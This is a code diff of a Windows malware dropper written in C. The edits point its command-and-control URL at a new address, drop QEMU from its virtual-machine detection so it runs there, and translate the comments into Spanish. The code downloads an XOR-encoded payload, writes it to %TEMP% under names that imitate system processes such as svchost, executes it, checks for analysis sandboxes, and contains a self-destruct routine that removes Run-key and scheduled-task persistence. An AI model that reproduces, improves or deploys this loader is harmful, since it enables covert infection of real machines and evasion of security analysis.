@@ -8,7 +8,7 @@
 #pragma comment(lib, "crypt32.lib")
 
 // === CONFIGURATION ===
-#define C2_URL "http://192.168.1.10/beacon.enc"
+#define C2_URL "http://192.168.122.1:8080/s/beacon.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 10)  // 10 MB
 
@@ -58,7 +58,7 @@ void selfDestruct() {
         return;
     }
     
-    // Delete from registry
+    // Eliminar del registro
     HKEY hKey;
     if (RegOpenKeyExA(HKEY_CURRENT_USER, 
         "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
@@ -67,10 +67,10 @@ void selfDestruct() {
         RegCloseKey(hKey);
     }
     
-    // Delete scheduled task
+    // Eliminar tarea programada
     system("schtasks /delete /tn \"SystemMaintenanceTask\" /f > nul 2>&1");
     
-    // Prepare robust PowerShell command, ESCAPED FOR BASH
+    // Preparar comando PowerShell robusto, ESCAPADO PARA BASH
     char cmd[2048];
     snprintf(cmd, sizeof(cmd),
         "cmd.exe /c "
@@ -147,7 +147,7 @@ BOOL anti_analysis() {
         char buffer[256];
         DWORD size = sizeof(buffer);
         if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "QEMU") || strstr(buffer, "XEN")) {
+            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "XEN")) {
                 RegCloseKey(hKey);
                 return TRUE;
             }
@@ -178,9 +178,9 @@ BOOL base64_decode(LPCSTR input, DWORD input_len, BYTE** output, DWORD* output_l
     return *output && CryptStringToBinaryA(input, input_len, CRYPT_STRING_BASE64, *output, output_len, NULL, NULL);
 }
 
-// === DOWNLOAD ===
+// === DESCARGA ===
 HGLOBAL download_payload() {
-    Sleep(rand() % 15000 + 10000);  // Jitter 10-25 sec
+    Sleep(rand() % 15000 + 10000);  // Jitter 10-25 seg
 
     HINTERNET hInt = InternetOpenA("Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
                                    INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
@@ -231,7 +231,7 @@ int main() {
     // Anti-analysis
     if (anti_analysis()) return 1;
 
-    // Download
+    // Descargar
     HGLOBAL hPayload = download_payload();
     if (!hPayload) return 1;
 
@@ -248,7 +248,7 @@ int main() {
 
     xor_data(raw_payload, raw_len);
 
-    // Get %TEMP%
+    // Obtener %TEMP%
     char temp_path[MAX_PATH];
     if (!GetTempPathA(MAX_PATH, temp_path)) {
         HeapFree(GetProcessHeap(), 0, raw_payload);
@@ -260,7 +260,7 @@ int main() {
     const char* prefixes[] = { "svchost", "dllhost", "msiexec", "wmiprvse", "spoolsv" };
     sprintf(target_path, "%s%s.exe", temp_path, prefixes[rand() % 5]);
 
-    // Write file - NO DELETE_ON_CLOSE
+    // Escribir archivo - SIN DELETE_ON_CLOSE
     HANDLE hFile = CreateFileA(target_path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_TEMPORARY, NULL);
     if (hFile == INVALID_HANDLE_VALUE) {
         HeapFree(GetProcessHeap(), 0, raw_payload);
@@ -275,7 +275,7 @@ int main() {
     HeapFree(GetProcessHeap(), 0, raw_payload);
 
 
-    // Execute
+    // Ejecutar
     STARTUPINFOA si = {0};
     PROCESS_INFORMATION pi = {0};
     si.cb = sizeof(si);
@@ -284,7 +284,7 @@ int main() {
     if (CreateProcessA(target_path, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi)) {
         CloseHandle(pi.hThread);
         CloseHandle(pi.hProcess);
-        Sleep(2000);  // Wait for the beacon to start
+        Sleep(2000);  // Esperar a que el beacon inicie
         exec_ok = TRUE;
     }
     Sleep(3000); 
